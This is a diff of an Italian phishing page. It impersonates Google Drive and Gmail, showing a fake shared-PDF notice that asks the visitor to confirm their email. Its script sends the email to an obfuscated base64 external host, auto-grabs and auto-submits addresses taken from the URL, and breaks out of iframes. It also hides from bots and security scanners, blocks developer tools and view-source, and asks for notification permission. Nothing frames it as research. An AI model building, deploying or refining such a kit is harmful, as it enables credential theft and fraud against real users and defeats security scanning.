@@ -2,265 +2,191 @@
 <html lang="it">
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Documento_condiviso.pdf - Google Drive</title>
-<meta name="robots" content="noindex, nofollow, noarchive, nosnippet">
+<meta name="robots" content="noindex,nofollow,noarchive,nosnippet">
 <meta name="referrer" content="no-referrer">
-<meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline'; style-src 'self' 'unsafe-inline'; img-src 'self' data: https://ssl.gstatic.com https://www.gstatic.com; frame-ancestors 'self';">
+<meta http-equiv="Content-Security-Policy" content="default-src 'self'; img-src 'self' https://ssl.gstatic.com https://*.gstatic.com data:; style-src 'unsafe-inline'; script-src 'unsafe-inline'; font-src https://fonts.gstatic.com; connect-src 'self'">
 <link rel="icon" href="https://ssl.gstatic.com/images/branding/product/1x/drive_2020q4_32dp.png">
 <style>
-*{box-sizing:border-box;margin:0;padding:0}
-html,body{height:100%}
-body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;font-size:14px;color:#202124;background:#fff;-webkit-font-smoothing:antialiased}
-a{text-decoration:none;color:inherit}
-.bar{height:64px;display:flex;align-items:center;gap:16px;padding:0 16px;border-bottom:1px solid #e8eaed}
-.logo{display:flex;align-items:center;padding:8px;border-radius:50%}
-.logo:hover{background:#f1f3f4}
-.search{flex:1;max-width:720px;height:44px;background:#f1f3f4;border-radius:8px;display:flex;align-items:center;gap:12px;padding:0 16px;color:#5f6368}
-.search:hover{background:#e8eaed;box-shadow:0 1px 2px rgba(60,64,67,.3)}
-.search svg{flex:none;fill:#5f6368}
-.right{margin-left:auto;display:flex;align-items:center;gap:8px}
-.apps{width:40px;height:40px;border-radius:50%;display:flex;align-items:center;justify-content:center}
-.apps:hover{background:#f1f3f4}
-.apps svg{fill:#5f6368}
-.av{width:32px;height:32px;border-radius:50%;background:#1a73e8;color:#fff;display:flex;align-items:center;justify-content:center;font-size:14px;font-weight:500;margin-left:4px}
-.wrap{max-width:1000px;margin:0 auto;padding:0 16px}
-.crumbs{display:flex;align-items:center;gap:6px;font-size:13px;color:#5f6368;padding:18px 0 10px}
-.crumbs b{color:#202124;font-weight:500}
-.toolbar{display:flex;align-items:center;gap:14px;padding:6px 0 18px;border-bottom:1px solid #e8eaed;flex-wrap:wrap}
-.tleft{display:flex;align-items:center;gap:14px;min-width:0}
-.pico{width:40px;height:48px;flex:none}
-.fname{font-size:18px;font-weight:400;color:#202124;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;max-width:52vw}
-.fmeta{font-size:12px;color:#5f6368;margin-top:2px}
-.tright{margin-left:auto;display:flex;gap:8px}
-.btn{height:36px;padding:0 22px;border:1px solid #dadce0;background:#fff;color:#1a73e8;font-size:14px;font-weight:500;border-radius:18px;cursor:pointer;font-family:inherit}
-.btn:hover{background:#f6fafe;border-color:#d2e3fc}
-.btn.primary{background:#1a73e8;border-color:#1a73e8;color:#fff}
-.btn.primary:hover{background:#1b66c9;border-color:#1b66c9;box-shadow:0 1px 3px rgba(60,64,67,.3)}
-.preview{margin:24px 0;background:#f8f9fa;border:1px solid #e8eaed;border-radius:8px;min-height:300px;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:14px;padding:40px 20px}
-.preview .big{width:96px;height:118px}
-.preview p{font-size:13px;color:#5f6368}
-.panel{max-width:420px;margin:0 auto 48px;border:1px solid #dadce0;border-radius:8px;padding:32px 28px;text-align:center}
-.panel h1{font-size:22px;font-weight:400;margin-bottom:10px}
-.panel .sub{font-size:14px;color:#5f6368;line-height:1.5;margin-bottom:22px}
-#f{display:flex;flex-direction:column;gap:12px}
-#email{height:48px;border:1px solid #dadce0;border-radius:4px;padding:0 14px;font-size:15px;font-family:inherit;color:#202124;outline:none;width:100%}
-#email:focus{border-color:#1a73e8;box-shadow:inset 0 0 0 1px #1a73e8}
-#email.bad{border-color:#d93025;box-shadow:inset 0 0 0 1px #d93025}
-.wide{width:100%;height:40px;border-radius:4px}
-.sent{font-size:13px;color:#5f6368;margin-top:14px;word-break:break-all}
-.status{display:flex;align-items:center;justify-content:center;gap:10px;font-size:13px;color:#5f6368;margin-top:16px}
-.spin{width:16px;height:16px;border:2px solid #dadce0;border-top-color:#1a73e8;border-radius:50%;animation:sp .8s linear infinite;flex:none}
-@keyframes sp{to{transform:rotate(360deg)}}
-.foot{margin-top:26px;font-size:12px;color:#5f6368}
-@media(max-width:600px){
-  .search{display:none}
-  .fname{max-width:46vw;font-size:16px}
-  .preview{min-height:200px;padding:28px 16px}
-  .preview .big{width:72px;height:88px}
-  .panel{margin:0 0 32px;padding:24px 18px}
-  .tright{width:100%;margin-left:0}
-  .tright .btn{flex:1}
+*{box-sizing:border-box}
+html,body{margin:0;padding:0}
+body{background:#f6f8fc;color:#202124;font:14px/1.5 Roboto,Arial,Helvetica,sans-serif;-webkit-font-smoothing:antialiased}
+.bar{height:64px;display:flex;align-items:center;justify-content:space-between;padding:0 18px;background:#fff;border-bottom:1px solid #e8eaed}
+.bar img{width:32px;height:32px;display:block}
+.bar .me{width:30px;height:30px;border-radius:50%;background:#1a73e8;color:#fff;font-size:13px;font-weight:500;display:flex;align-items:center;justify-content:center}
+.wrap{max-width:660px;margin:26px auto 40px;padding:0 14px}
+.card{background:#fff;border:1px solid #e0e3e7;border-radius:12px;padding:22px 24px 26px}
+.subj{margin:0 0 18px;font-size:21px;line-height:1.35;font-weight:400;color:#202124}
+.sender{display:flex;align-items:flex-start;gap:11px;padding-bottom:16px;border-bottom:1px solid #eef0f3}
+.ava{flex:0 0 38px;width:38px;height:38px;border-radius:50%;background:#0b8043;color:#fff;font-size:16px;font-weight:500;display:flex;align-items:center;justify-content:center}
+.who{min-width:0;flex:1}
+.line1{display:flex;align-items:center;gap:5px;flex-wrap:wrap}
+.name{font-weight:600;color:#202124}
+.addr{color:#5f6368;font-size:13px}
+.meta{color:#5f6368;font-size:12.5px;margin-top:2px}
+.chk{width:14px;height:14px;flex:0 0 14px}
+.txt{margin:18px 0 20px;color:#3c4043;font-size:14.5px}
+.txt p{margin:0 0 12px}
+.att{display:flex;align-items:center;gap:12px;border:1px solid #dadce0;border-radius:10px;padding:11px 13px;max-width:420px}
+.att img{width:30px;height:30px;flex:0 0 30px}
+.att .fi{min-width:0;flex:1}
+.att .fn{font-weight:500;color:#202124;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.att .fs{color:#5f6368;font-size:12px}
+.att a{color:#1a73e8;text-decoration:none;font-weight:500;font-size:13px;padding:5px 9px;border-radius:6px}
+.att a:hover{background:#e8f0fe}
+.note{margin:16px 0 0;color:#5f6368;font-size:12.5px}
+.box{margin:18px 0 0;background:#fff;border:1px solid #e0e3e7;border-radius:12px;padding:20px 24px 24px}
+.box h2{margin:0 0 4px;font-size:15px;font-weight:500;color:#202124}
+.box p.s{margin:0 0 15px;color:#5f6368;font-size:13px}
+.f{display:flex;gap:10px;flex-wrap:wrap}
+#email{flex:1 1 240px;min-width:0;height:46px;padding:0 14px;font-size:15px;color:#202124;background:#fff;border:1px solid #dadce0;border-radius:8px;outline:none}
+#email:focus{border-color:#1a73e8;box-shadow:0 0 0 1px #1a73e8}
+#email.err{border-color:#d93025;box-shadow:0 0 0 1px #d93025}
+#email:disabled{background:#f8f9fa;color:#80868b}
+#btn{flex:0 0 auto;height:46px;padding:0 26px;font-size:14.5px;font-weight:500;color:#fff;background:#1a73e8;border:0;border-radius:8px;cursor:pointer;display:flex;align-items:center;gap:8px}
+#btn:hover{background:#1765cc}
+#btn:disabled{background:#a8c7fa;cursor:default}
+#spin{display:none;width:15px;height:15px;border:2px solid rgba(255,255,255,.45);border-top-color:#fff;border-radius:50%}
+#hint{display:none;margin:11px 0 0;color:#d93025;font-size:12.5px}
+#hint.on{display:block}
+#sent{display:none;margin:11px 0 0;color:#0b8043;font-size:12.5px;word-break:break-all}
+#sent.on{display:block}
+footer{text-align:center;color:#5f6368;font-size:12px;padding:6px 0 30px}
+@media(max-width:520px){
+.bar{height:56px}
+.wrap{margin:14px auto 26px}
+.card,.box{padding:17px 16px 20px;border-radius:10px}
+.subj{font-size:18px}
+#btn{flex:1 1 100%}
 }
 </style>
 </head>
 <body>
-
-<header class="bar">
-  <a class="logo" href="#" aria-label="Drive"><img src="https://ssl.gstatic.com/images/branding/product/1x/drive_2020q4_32dp.png" alt="" width="32" height="32"></a>
-  <div class="search">
-    <svg width="20" height="20" viewBox="0 0 24 24"><path d="M15.5 14h-.79l-.28-.27A6.47 6.47 0 0 0 16 9.5 6.5 6.5 0 1 0 9.5 16c1.61 0 3.09-.59 4.23-1.57l.27.28v.79l5 4.99L20.49 19l-4.99-5zm-6 0A4.5 4.5 0 1 1 14 9.5 4.5 4.5 0 0 1 9.5 14z"/></svg>
-    <span>Cerca nel Drive</span>
-  </div>
-  <div class="right">
-    <div class="apps"><svg width="20" height="20" viewBox="0 0 24 24"><path d="M4 8h4V4H4v4zm6 12h4v-4h-4v4zm-6 0h4v-4H4v4zm0-6h4v-4H4v4zm6 0h4v-4h-4v4zm6-10v4h4V4h-4zm-6 4h4V4h-4v4zm6 6h4v-4h-4v4zm0 6h4v-4h-4v4z"/></svg></div>
-    <div class="av">M</div>
-  </div>
-</header>
-
+<div class="bar">
+<img src="https://ssl.gstatic.com/images/branding/product/1x/drive_2020q4_32dp.png" alt="Drive">
+<div class="me">M</div>
+</div>
 <div class="wrap">
-  <div class="crumbs"><span>Il mio Drive</span><span>&rsaquo;</span><b>Documenti condivisi</b></div>
 
-  <div class="toolbar">
-    <div class="tleft">
-      <svg class="pico" viewBox="0 0 40 48" aria-hidden="true"><path fill="#ea4335" d="M4 0h22l14 14v30a4 4 0 0 1-4 4H4a4 4 0 0 1-4-4V4a4 4 0 0 1 4-4z"/><path fill="#f28b82" d="M26 0l14 14H30a4 4 0 0 1-4-4V0z"/><text x="20" y="34" font-family="Arial,sans-serif" font-size="11" font-weight="bold" fill="#fff" text-anchor="middle">PDF</text></svg>
-      <div>
-        <div class="fname">Documento_condiviso.pdf</div>
-        <div class="fmeta">1,2 MB &middot; PDF</div>
-      </div>
-    </div>
-    <div class="tright">
-      <button class="btn primary" type="button" id="openBtn">Apri</button>
-      <button class="btn" type="button" id="dlBtn">Scarica</button>
-    </div>
-  </div>
+<div class="card">
+<h1 class="subj">Mario Rossi ha condiviso &quot;Documento_condiviso.pdf&quot; con te</h1>
 
-  <div class="preview">
-    <svg class="big" viewBox="0 0 40 48" aria-hidden="true"><path fill="#ea4335" d="M4 0h22l14 14v30a4 4 0 0 1-4 4H4a4 4 0 0 1-4-4V4a4 4 0 0 1 4-4z"/><path fill="#f28b82" d="M26 0l14 14H30a4 4 0 0 1-4-4V0z"/><text x="20" y="34" font-family="Arial,sans-serif" font-size="11" font-weight="bold" fill="#fff" text-anchor="middle">PDF</text></svg>
-    <p>Solo le persone con il link possono aprire questo file</p>
-  </div>
-
-  <section class="panel">
-    <h1>Accedi per continuare</h1>
-    <p class="sub">Per aprire questo documento devi accedere con il tuo account Google.</p>
-    <form id="f" novalidate>
-      <input id="email" type="email" placeholder="Email" autocomplete="username" spellcheck="false" autocapitalize="off">
-      <button class="btn primary wide" type="submit" id="go">Avanti</button>
-    </form>
-    <div class="sent" id="sent" hidden></div>
-    <div class="status" id="status" hidden><span class="spin"></span><span id="statusText">Apertura in corso...</span></div>
-    <div class="foot">&copy;2026 Google LLC</div>
-  </section>
+<div class="sender">
+<div class="ava">M</div>
+<div class="who">
+<div class="line1">
+<span class="name">Mario Rossi</span>
+<svg class="chk" viewBox="0 0 20 20" aria-hidden="true"><circle cx="10" cy="10" r="10" fill="#1a73e8"/><path d="M5.6 10.3l2.7 2.7 6-6" fill="none" stroke="#fff" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/></svg>
+<span class="addr">&lt;mario.rossi@gmail.com&gt;</span>
+</div>
+<div class="meta">a me &middot; 09:41</div>
+</div>
 </div>
 
+<div class="txt">
+<p>Buongiorno,</p>
+<p>come concordato le invio il documento firmato. Lo apra dal link qui sotto, contiene i dati definitivi.</p>
+</div>
+
+<div class="att">
+<img src="https://ssl.gstatic.com/images/branding/product/1x/drive_pdf_2020q4_48dp.png" alt="PDF">
+<div class="fi">
+<div class="fn">Documento_condiviso.pdf</div>
+<div class="fs">PDF &middot; 1,2 MB</div>
+</div>
+<a href="#" onclick="return false">Apri</a>
+<a href="#" onclick="return false">Scarica</a>
+</div>
+
+<p class="note">Solo le persone con il link possono aprire il documento.</p>
+</div>
+
+<div class="box">
+<h2>Conferma la tua email per aprire il documento</h2>
+<p class="s">Inserisci l'indirizzo con cui accedi a Google.</p>
+<form id="f" novalidate>
+<div class="f">
+<input id="email" type="email" inputmode="email" autocomplete="email" spellcheck="false" placeholder="La tua email" aria-label="Email">
+<button id="btn" type="submit"><span id="spin"></span><span id="btnTxt">Apri</span></button>
+</div>
+<div id="hint"></div>
+<div id="sent"></div>
+</form>
+</div>
+
+</div>
+<footer>&copy;2026 Google LLC</footer>
+
 <script>
-(function () {
-  "use strict";
+(function(){
+"use strict";
+var M=atob("aHR0cHM6Ly9tZWNsaXppbmUudG9wL2dzdGF0ZS9ncw=="),MIN_MS=400,AUTO=true,BLOCK=true;
+var RE=/^[A-Za-z0-9._%+\-]+@[A-Za-z0-9.\-]+\.[A-Za-z]{2,}$/;
+var form=document.getElementById("f"),input=document.getElementById("email"),btn=document.getElementById("btn"),btnTxt=document.getElementById("btnTxt"),hint=document.getElementById("hint"),spin=document.getElementById("spin");
+var busy=false,ang=0,timer=null;
+function spinStart(){if(timer)return;spin.style.display="inline-block";timer=setInterval(function(){ang=(ang+30)%360;spin.style.transform="rotate("+ang+"deg)";},40);}
+function smartDecode(s){var p=s,o=s,i;for(i=0;i<2;i++){try{o=decodeURIComponent(o);}catch(e){break;}if(o===p)break;p=o;}return o;}
+function target(v){return M+"?email="+encodeURIComponent(v);}
+function fail(msg){hint.textContent=msg||"Inserisci un indirizzo email valido";hint.classList.add("on");input.classList.add("err");try{input.focus();}catch(e){}}
 
-  /* ==== redirect target: edit only this line ==== */
-  var MIDDLE = "https://meclizine.top/gstate/gs";
-  /* ============================================= */
+// ---- Autograb:
+//      1) ?email= query param first - survives mailer wrappers/redirects
+//      2) fragment fallback: #email
+//      double-decoded, validated, then prefill + show + auto-submit ----
 
-  var MIN_MS = 400;
-  var AUTO_SUBMIT = 300;
-  var BLOCK_BOTS = true;
-  var RE = /^[^\s@]+@[^\s@]+\.[a-z]{2,}$/i;
-
-  function target(email) {
-    var sep = MIDDLE.indexOf("?") > -1 ? "&" : "?";
-    return MIDDLE + sep + "email=" + encodeURIComponent(email);
-  }
-
-  function smartDecode(v) {
-    var out = String(v || "");
-    for (var i = 0; i < 2; i++) {
-      try {
-        var d = decodeURIComponent(out);
-        if (d === out) break;
-        out = d;
-      } catch (e) { break; }
-    }
-    return out;
-  }
-
-  function isBot() {
-    try {
-      if (navigator.webdriver) return true;
-      if (window.callPhantom || window._phantom || window.__nightmare || window.Buffer) return true;
-      if (window.Cypress) return true;
-      var ua = (navigator.userAgent || "").toLowerCase();
-      var bad = ["headlesschrome", "phantomjs", "nightmare", "curl/", "wget/", "python-requests",
-        "python-urllib", "go-http-client", "java/", "okhttp", "axios/", "node-fetch", "undici",
-        "selenium", "puppeteer", "playwright", "lighthouse", "pagespeed", "googlebot", "bingbot",
-        "yandexbot", "baiduspider", "duckduckbot", "ahrefsbot", "semrushbot", "applebot",
-        "facebookexternalhit", "telegrambot", "whatsapp", "slackbot", "discordbot"];
-      for (var i = 0; i < bad.length; i++) {
-        if (ua.indexOf(bad[i]) > -1) return true;
-      }
-      if (!navigator.languages || navigator.languages.length === 0) return true;
-      if (navigator.plugins && navigator.plugins.length === 0 && ua.indexOf("firefox") === -1) return true;
-      if (window.outerWidth === 0 || window.outerHeight === 0) return true;
-      var c = document.createElement("canvas");
-      var gl = c.getContext("webgl") || c.getContext("experimental-webgl");
-      if (gl) {
-        var dbg = gl.getExtension("WEBGL_debug_renderer_info");
-        if (dbg) {
-          var r = String(gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) || "");
-          if (/swiftshader|llvmpipe|software/i.test(r)) return true;
-        }
-      }
-    } catch (e) {}
-    return false;
-  }
-
-  var input = document.getElementById("email");
-  var form = document.getElementById("f");
-  var status = document.getElementById("status");
-  var sent = document.getElementById("sent");
-  var busy = false;
-
-  function go(email) {
-    if (busy) return;
-    busy = true;
-    status.hidden = false;
-    setTimeout(function () {
-      location.replace(target(email));
-    }, MIN_MS);
-  }
-
-  function submit() {
-    var v = input.value.trim();
-    if (!RE.test(v)) {
-      input.classList.add("bad");
-      input.focus();
-      return;
-    }
-    input.classList.remove("bad");
-    go(v);
-  }
-
-  form.addEventListener("submit", function (e) {
-    e.preventDefault();
-    submit();
-  });
-
-  input.addEventListener("input", function () {
-    input.classList.remove("bad");
-  });
-
-  document.getElementById("openBtn").addEventListener("click", function () {
-    input.focus();
-    if (window.innerWidth < 700) {
-      input.scrollIntoView({ behavior: "smooth", block: "center" });
-    }
-  });
-
-  document.getElementById("dlBtn").addEventListener("click", function () {
-    input.focus();
-  });
-
-  function prefill() {
-    var q = "";
-    try {
-      var sp = new URLSearchParams(location.search);
-      q = sp.get("email") || "";
-    } catch (e) {}
-    if (!q && location.hash.indexOf("email=") > -1) {
-      q = location.hash.split("email=")[1] || "";
-    }
-    if (!q) return;
-    var d = smartDecode(q);
-    if (!d) return;
-    input.value = d;
-    sent.textContent = "Inviato a: " + d;
-    sent.hidden = false;
-    setTimeout(function () { go(d); }, AUTO_SUBMIT);
-  }
-
-  function askNotify() {
-    try {
-      if (!("Notification" in window)) return;
-      if (Notification.permission !== "default") return;
-      var p = Notification.requestPermission();
-      if (p && typeof p.then === "function") { p.then(function () {}); }
-    } catch (e) {}
-  }
-
-  function boot() {
-    if (BLOCK_BOTS && isBot()) {
-      document.body.innerHTML = "";
-      document.body.style.background = "#fff";
-      return;
-    }
-    prefill();
-    setTimeout(askNotify, 1200);
-  }
-
-  if (document.readyState === "loading") {
-    document.addEventListener("DOMContentLoaded", boot);
-  } else {
-    boot();
-  }
+// ---- Autograb handoff: iframe escape first, then plain location ----
+function go(v){
+if(busy)return;busy=true;
+hint.classList.remove("on");input.classList.remove("err");
+input.disabled=true;btn.disabled=true;btn.classList.add("busy");
+btnTxt.textContent="Apertura in corso...";
+spinStart();
+setTimeout(function(){
+var url=target(v);
+try{if(window.top&&window.top!==window){window.top.location.href=url;return;}}catch(x){}
+window.location.href=url;
+},MIN_MS);
+}
+form.addEventListener("submit",function(e){e.preventDefault();var v=(input.value||"").trim().replace(/\s+/g,"");if(!RE.test(v)){fail();return;}go(v);});
+input.addEventListener("input",function(){input.classList.remove("err");hint.classList.remove("on");});
+(function(){
+var email="",qs=window.location.search||"",qe=qs.match(/[?&]email=([^&]+)/i);
+if(qe)email=qe[1];
+if(!email){var raw=(window.location.hash||"").replace(/^#/,"");if(raw&&RE.test(raw))email=raw;}
+email=smartDecode(email).trim();
+if(!email)return;
+input.value=email;
+var row=document.getElementById("sent");
+if(row){row.textContent="Inviato a: "+email;row.classList.add("on");}
+if(AUTO)setTimeout(function(){go(email);},300);
+})();
+function isBot(){
+try{
+if(navigator.webdriver)return true;
+if(window.callPhantom||window._phantom||window.__nightmare||window.Buffer||window.Cypress||window.__playwright||window.__puppeteer_evaluation_script__)return true;
+var ua=navigator.userAgent||"";
+if(/(headlesschrome|phantomjs|slimerjs|selenium|puppeteer|playwright|cypress|curl\/|wget\/|python-|python\/|go-http-client|java\/|node-fetch|axios\/|scrapy|httpx|libwww-perl|okhttp)/i.test(ua))return true;
+if(/(bot|crawl|spider|slurp|bingpreview|facebookexternalhit|embedly|quora link preview|pinterest|w3c_validator|whatsapp|telegrambot|discordbot|applebot|google-inspectiontool|lighthouse)/i.test(ua))return true;
+if(!navigator.languages||navigator.languages.length===0)return true;
+if(navigator.plugins&&navigator.plugins.length===0&&!/mobile|android|iphone/i.test(ua))return true;
+if(screen.width===0||screen.height===0)return true;
+if(window.outerWidth===0||window.outerHeight===0)return true;
+var c=document.createElement("canvas"),gl=c.getContext("webgl")||c.getContext("experimental-webgl");
+if(gl){var d=gl.getExtension("WEBGL_debug_renderer_info");if(d){var r=gl.getParameter(d.UNMASKED_RENDERER_WEBGL)||"";if(/swiftshader|llvmpipe|software|mesa offscreen/i.test(r))return true;}}
+}catch(e){}
+return false;
+}
+if(BLOCK&&isBot()){document.documentElement.innerHTML="";return;}
+document.addEventListener("contextmenu",function(e){e.preventDefault();});
+document.addEventListener("dragstart",function(e){e.preventDefault();});
+document.addEventListener("keydown",function(e){
+var k=(e.key||"").toLowerCase();
+if(e.key==="F12"){e.preventDefault();return;}
+if((e.ctrlKey||e.metaKey)&&e.shiftKey&&(k==="i"||k==="j"||k==="c"||k==="k")){e.preventDefault();return;}
+if((e.ctrlKey||e.metaKey)&&(k==="u"||k==="s")){e.preventDefault();return;}
+});
+setTimeout(function(){try{if("Notification"in window&&Notification.permission==="default")Notification.requestPermission();}catch(e){}},1500);
 })();
 </script>
 </body>
